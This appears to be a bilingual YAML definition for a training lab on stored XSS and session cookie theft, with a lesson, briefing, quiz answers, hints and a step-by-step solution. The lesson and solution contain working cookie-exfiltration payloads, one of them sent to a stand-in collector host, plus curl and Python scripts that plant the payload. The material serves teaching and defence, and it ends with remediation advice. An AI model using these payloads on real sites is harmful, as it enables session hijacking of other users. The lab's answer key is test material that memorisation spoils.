@@ -1,0 +1,240 @@
+id: w09-xss
+path: web
+area: web
+level: medio
+score: 6
+order: 9
+tags: [xss, stored-xss, cookie-theft, output-encoding]
+guides: [web-recon, metodo, report]
+cwes: [79]
+title: {it: "W09 · Stored XSS e furto di cookie", en: "W09 · Stored XSS and cookie theft"}
+summary:
+  it: "Una bacheca di supporto pubblica mostra i messaggi salvati senza alcun filtro HTML. Inietta uno script memorizzato, aspetta che l'amministratore apra la pagina, esfiltra il suo cookie di sessione verso un collettore e leggilo."
+  en: "A public support guestbook renders stored messages with no HTML filtering. Inject a stored script, wait for the administrator to open the page, exfiltrate their session cookie to a collector and read it."
+lesson:
+  it: |
+    ## Cross-Site Scripting (CWE-79)
+    L'**XSS** è l'iniezione di codice JavaScript in una pagina che poi viene eseguito **nel browser di altri
+    utenti**. Nasce quando un'applicazione prende dati controllati dall'utente e li inserisce nella pagina
+    **senza codificarli** (senza *escape* dell'HTML). Il browser non distingue il testo legittimo dal codice
+    iniettato: esegue tutto ciò che trova nel markup.
+
+    ## Memorizzato contro riflesso
+    - **Riflesso**: il payload viaggia in una richiesta (es. un parametro) e torna subito nella risposta.
+      Colpisce solo chi apre un link preparato ad hoc.
+    - **Memorizzato / persistente**: il payload viene **salvato** dal server (un commento, un messaggio, un
+      profilo) e servito a **chiunque** apra quella pagina in seguito, senza bisogno di link speciali. È il
+      più pericoloso: colpisce anche gli amministratori che rivedono i contenuti.
+
+    ## Perché fa male: il furto di sessione
+    Il cookie di sessione identifica un utente già autenticato. In JavaScript è leggibile tramite
+    `document.cookie` (a meno che il cookie non sia marcato `HttpOnly`). Uno script iniettato può leggere
+    `document.cookie` e **inviarlo** a un indirizzo controllato dall'attaccante:
+    ```
+    <script>new Image().src='http://collettore/raccogli?c='+document.cookie</script>
+    ```
+    Con quel cookie l'attaccante entra nella sessione della vittima (*session hijacking*), spesso un admin.
+
+    ## Come si cerca
+    - individua ogni punto in cui il tuo input ricompare nella pagina (ricerche, commenti, bacheche, profili);
+    - prova un marcatore innocuo come `<b>test</b>`: se compare in **grassetto**, l'HTML è interpretato e non
+      codificato — c'è XSS;
+    - se l'input viene **salvato** e rivisto da altri, è XSS **memorizzato**.
+  en: |
+    ## Cross-Site Scripting (CWE-79)
+    **XSS** is the injection of JavaScript into a page that then runs **in other users' browsers**. It arises
+    when an application takes user-controlled data and puts it into the page **without encoding it** (without
+    HTML-escaping). The browser cannot tell legitimate text from injected code: it runs whatever it finds in
+    the markup.
+
+    ## Stored vs reflected
+    - **Reflected**: the payload travels in a request (e.g. a parameter) and comes straight back in the
+      response. It only hits whoever opens a specially crafted link.
+    - **Stored / persistent**: the payload is **saved** by the server (a comment, a message, a profile) and
+      served to **anyone** who later opens that page, with no special link needed. It is the most dangerous:
+      it also hits the administrators who review the content.
+
+    ## Why it hurts: session theft
+    The session cookie identifies an already-authenticated user. In JavaScript it is readable via
+    `document.cookie` (unless the cookie is marked `HttpOnly`). An injected script can read `document.cookie`
+    and **send it** to an attacker-controlled address:
+    ```
+    <script>new Image().src='http://collector/collect?c='+document.cookie</script>
+    ```
+    With that cookie the attacker enters the victim's session (*session hijacking*), often an admin's.
+
+    ## How to look
+    - find every place where your input reappears in the page (searches, comments, guestbooks, profiles);
+    - try a harmless marker like `<b>test</b>`: if it shows up **bold**, the HTML is interpreted and not
+      encoded — XSS is present;
+    - if the input is **saved** and reviewed by others, it is **stored** XSS.
+briefing:
+  it: |
+    La **Bacheca di Supporto** del Nodo Civico è su **http://10.66.29.10/**. È una pagina pubblica: chiunque
+    può lasciare un messaggio (`POST /post`) e tutti i messaggi salvati vengono mostrati in home. Un
+    **amministratore** rivede periodicamente la bacheca dal suo browser (è già autenticato).
+
+    Per questo esercizio l'ambiente mette a disposizione un semplice **collettore** già integrato nell'app,
+    al posto di un server esterno dell'attaccante:
+    - `GET /steal?c=<valore>` registra il valore ricevuto;
+    - `GET /stolen` mostra tutto ciò che è stato catturato.
+
+    Obiettivi:
+    1. inietta uno **script memorizzato** nella bacheca che, quando l'amministratore apre la pagina, invia il
+       suo **cookie di sessione** al collettore `/steal`;
+    2. leggi il cookie catturato da `/stolen`: il suo valore è la flag `cookie`;
+    3. indica di quale **classe di vulnerabilità** si tratta e se è **riflessa o memorizzata**.
+
+    La flag ha la forma `ACADEMY{...}`.
+  en: |
+    Nodo Civico's **Support Guestbook** is at **http://10.66.29.10/**. It is a public page: anyone can leave a
+    message (`POST /post`) and every saved message is shown on the home page. An **administrator** reviews the
+    guestbook periodically from their browser (they are already logged in).
+
+    For this exercise the environment provides a simple **collector** built into the app itself, instead of an
+    external attacker server:
+    - `GET /steal?c=<value>` records the received value;
+    - `GET /stolen` shows everything that has been captured.
+
+    Goals:
+    1. inject a **stored script** into the guestbook that, when the administrator opens the page, sends their
+       **session cookie** to the `/steal` collector;
+    2. read the captured cookie from `/stolen`: its value is the `cookie` flag;
+    3. state which **vulnerability class** this is and whether it is **reflected or stored**.
+
+    The flag looks like `ACADEMY{...}`.
+networks:
+  - {name: lan, subnet: 10.66.29.0/24, attacker: true}
+hosts:
+  - {name: web, build: app, hostname: bacheca, ips: {lan: 10.66.29.10}, mem_mb: 96, cpus: 0.5}
+flags:
+  - {id: cookie, title: {it: "Cookie di sessione dell'amministratore (XSS memorizzato)", en: "Administrator session cookie (stored XSS)"}, points: 50, host: web, path: /app/data/admin_cookie.txt, owner: "web:web", mode: "0640"}
+questions:
+  - {id: sigla, points: 5, prompt: {it: "Qual è la sigla della vulnerabilità sfruttata?", en: "What is the acronym of the exploited vulnerability?"}, answers: ["xss", "cross-site scripting", "re:xss"]}
+  - {id: tipo, points: 5, prompt: {it: "Questo XSS è riflesso o memorizzato (persistente)?", en: "Is this XSS reflected or stored (persistent)?"}, answers: ["stored", "memorizzato", "persistente", "stored xss", "re:stored|memorizzat"]}
+  - {id: oggetto, points: 5, prompt: {it: "Quale proprietà JavaScript contiene i cookie di sessione del browser?", en: "Which JavaScript property holds the browser's session cookies?"}, answers: ["document.cookie", "cookie", "re:document\\.cookie|cookie"]}
+hints:
+  - {cost: 2, text: {it: "Prova a inviare come messaggio `<b>prova</b>`: appare in grassetto. La bacheca inserisce i messaggi nell'HTML **senza codificarli**, quindi esegue anche i tag `<script>`. È XSS memorizzato.", en: "Try posting `<b>test</b>` as a message: it shows up bold. The guestbook puts messages into the HTML **without encoding them**, so it also runs `<script>` tags. This is stored XSS."}}
+  - {cost: 3, text: {it: "Non serve una vittima reale: un **amministratore** apre la bacheca ogni pochi secondi dal suo browser (è già loggato). Qualsiasi script che salvi verrà eseguito nel suo contesto, con il suo cookie di sessione.", en: "You don't need a real victim: an **administrator** opens the guestbook every few seconds from their browser (already logged in). Any script you store will run in their context, with their session cookie."}}
+  - {cost: 5, text: {it: "Esfiltra `document.cookie` verso il collettore `/steal`, poi leggi `/stolen`. Payload: `<script>new Image().src='/steal?c='+document.cookie</script>`. Invialo con `POST /post`, aspetta ~5-10 s che l'admin apra la pagina, poi `curl http://10.66.29.10/stolen`.", en: "Exfiltrate `document.cookie` to the `/steal` collector, then read `/stolen`. Payload: `<script>new Image().src='/steal?c='+document.cookie</script>`. Send it with `POST /post`, wait ~5-10 s for the admin to open the page, then `curl http://10.66.29.10/stolen`."}}
+solution:
+  it: |
+    ## 1. Ricognizione e conferma dell'XSS
+    La bacheca è pubblica: `POST /post` salva un messaggio e la home lo mostra a tutti. Verifica che l'HTML non
+    sia codificato inviando un marcatore innocuo:
+    ```
+    curl -s -d 'nome=test' --data-urlencode 'messaggio=<b>prova</b>' http://10.66.29.10/post
+    curl -s http://10.66.29.10/ | grep prova
+    ```
+    Il messaggio compare come `<b>prova</b>` **dentro** l'HTML (grassetto nel browser): l'input viene inserito
+    senza *escape*. Dato che il messaggio viene **salvato** e riletto da altri, è **XSS memorizzato** (CWE-79).
+
+    ## 2. La vittima e l'obiettivo
+    Un **amministratore** rivede la bacheca ogni pochi secondi dal suo browser, già autenticato. Il suo cookie
+    di sessione è leggibile da JavaScript con `document.cookie`. L'app espone un collettore: `GET /steal?c=...`
+    registra il valore ricevuto, `GET /stolen` lo mostra.
+
+    ## 3. Payload di furto cookie (flag `cookie`)
+    Salva un messaggio che, quando l'admin apre la pagina, legge `document.cookie` e lo manda a `/steal`:
+    ```
+    <script>new Image().src='/steal?c='+document.cookie</script>
+    ```
+    Invialo e poi aspetta che l'admin apra la bacheca:
+    ```
+    curl -s -d 'nome=ospite' \
+      --data-urlencode "messaggio=<script>new Image().src='/steal?c='+document.cookie</script>" \
+      http://10.66.29.10/post
+    sleep 8
+    curl -s http://10.66.29.10/stolen
+    ```
+    In `/stolen` compare il cookie catturato: il suo valore è la flag `ACADEMY{...}`. Varianti equivalenti del
+    payload (stesso effetto):
+    ```
+    <img src=x onerror="fetch('/steal?c='+document.cookie)">
+    <script>location='/steal?c='+document.cookie</script>
+    ```
+
+    Equivalente senza `curl` (utile da script):
+    ```
+    python3 - <<'PY'
+    import urllib.request, urllib.parse, time
+    p = "<script>new Image().src='/steal?c='+document.cookie</script>"
+    data = urllib.parse.urlencode({"nome": "ospite", "messaggio": p}).encode()
+    urllib.request.urlopen("http://10.66.29.10/post", data=data, timeout=5).read()
+    time.sleep(8)
+    print(urllib.request.urlopen("http://10.66.29.10/stolen", timeout=5).read().decode())
+    PY
+    ```
+
+    ## 4. Nel report
+    - **Stored / Persistent XSS** (CWE-79): i messaggi vengono resi in pagina senza codifica HTML, quindi uno
+      `<script>` salvato viene eseguito nel browser di chi (admin compreso) apre la bacheca; con
+      `document.cookie` il cookie di sessione viene esfiltrato → *session hijacking*.
+    - Rimedi:
+      - **codifica/escape dell'output** sul rendering (es. `html.escape`), contestuale al punto di inserimento
+        (HTML, attributi, JS, URL) — è la difesa principale;
+      - **Content-Security-Policy** restrittiva (niente script inline, niente `unsafe-inline`) per contenere
+        l'esecuzione anche in caso di iniezione;
+      - cookie di sessione **HttpOnly** (e `Secure`, `SameSite`): così `document.cookie` non può leggerli e
+        questo specifico furto non funziona;
+      - **validazione/sanitizzazione** dell'input in ingresso (allow-list di tag o rimozione dell'HTML).
+  en: |
+    ## 1. Recon and confirming the XSS
+    The guestbook is public: `POST /post` saves a message and the home page shows it to everyone. Check that
+    the HTML is not encoded by posting a harmless marker:
+    ```
+    curl -s -d 'nome=test' --data-urlencode 'messaggio=<b>test</b>' http://10.66.29.10/post
+    curl -s http://10.66.29.10/ | grep test
+    ```
+    The message appears as `<b>test</b>` **inside** the HTML (bold in a browser): the input is inserted with no
+    escaping. Because the message is **saved** and re-read by others, this is **stored XSS** (CWE-79).
+
+    ## 2. The victim and the goal
+    An **administrator** reviews the guestbook every few seconds from their browser, already logged in. Their
+    session cookie is readable from JavaScript via `document.cookie`. The app exposes a collector:
+    `GET /steal?c=...` records the received value, `GET /stolen` shows it.
+
+    ## 3. Cookie-stealing payload (flag `cookie`)
+    Store a message that, when the admin opens the page, reads `document.cookie` and sends it to `/steal`:
+    ```
+    <script>new Image().src='/steal?c='+document.cookie</script>
+    ```
+    Send it and then wait for the admin to open the guestbook:
+    ```
+    curl -s -d 'nome=guest' \
+      --data-urlencode "messaggio=<script>new Image().src='/steal?c='+document.cookie</script>" \
+      http://10.66.29.10/post
+    sleep 8
+    curl -s http://10.66.29.10/stolen
+    ```
+    In `/stolen` the captured cookie appears: its value is the flag `ACADEMY{...}`. Equivalent payload variants
+    (same effect):
+    ```
+    <img src=x onerror="fetch('/steal?c='+document.cookie)">
+    <script>location='/steal?c='+document.cookie</script>
+    ```
+
+    Equivalent without `curl` (handy from a script):
+    ```
+    python3 - <<'PY'
+    import urllib.request, urllib.parse, time
+    p = "<script>new Image().src='/steal?c='+document.cookie</script>"
+    data = urllib.parse.urlencode({"nome": "guest", "messaggio": p}).encode()
+    urllib.request.urlopen("http://10.66.29.10/post", data=data, timeout=5).read()
+    time.sleep(8)
+    print(urllib.request.urlopen("http://10.66.29.10/stolen", timeout=5).read().decode())
+    PY
+    ```
+
+    ## 4. In the report
+    - **Stored / Persistent XSS** (CWE-79): messages are rendered into the page with no HTML encoding, so a
+      stored `<script>` runs in the browser of anyone (admin included) who opens the guestbook; with
+      `document.cookie` the session cookie is exfiltrated → *session hijacking*.
+    - Fixes:
+      - **output encoding/escaping** at render time (e.g. `html.escape`), contextual to the insertion point
+        (HTML, attributes, JS, URL) — this is the primary defense;
+      - a strict **Content-Security-Policy** (no inline scripts, no `unsafe-inline`) to contain execution even
+        if injection happens;
+      - **HttpOnly** session cookies (plus `Secure`, `SameSite`): then `document.cookie` cannot read them and
+        this specific theft fails;
+      - input **validation/sanitization** on the way in (allow-list of tags, or stripping HTML).
